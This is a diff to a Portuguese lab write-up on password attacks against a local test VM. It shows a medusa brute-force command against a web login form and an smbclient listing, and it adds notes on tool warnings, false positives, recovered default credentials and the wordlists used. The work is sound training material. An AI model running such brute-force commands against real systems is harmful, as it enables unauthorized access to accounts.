@@ -85,7 +85,13 @@ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
 -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
 -m 'FAIL=Login failed' -t 6
 
-# Retornando as credenciais válidas user: admin e senha: password, garantindo acesso ao site e permitindo acesso a formulários e bancos de dados.
+# Durante o teste, a ferramenta retornou avisos de parâmetros inválidos:
+WARNING: Invalid method: PAGE
+WARNING: Invalid method: FORM
+WARNING: Invalid method: FAIL=Login failed
+Ao ignorar o filtro de falha, acabou por gerar diversos falsos positivos.
+
+# Após algumas tentativas acabou retornando as credenciais válidas user: admin e senha: password, garantindo acesso ao site e permitindo acesso a formulários e bancos de dados.
 
 
 
@@ -127,6 +133,6 @@ smbclient -L //192.168.56.101 -U msfadmin
 
 ##  Wordlists Utilizadas
 
-# users.txt, pass.txt, smb_users.txt e senhas_spray.txt
+# users.txt, pass.txt, smb_users.txt, senhas_spray.txt, user_list.txt, pass_list.txt, user_list_web.txt e pass_list_web.txt.
 
 # Wordlists simples para fins didáticos, utilizadas nas práticas.
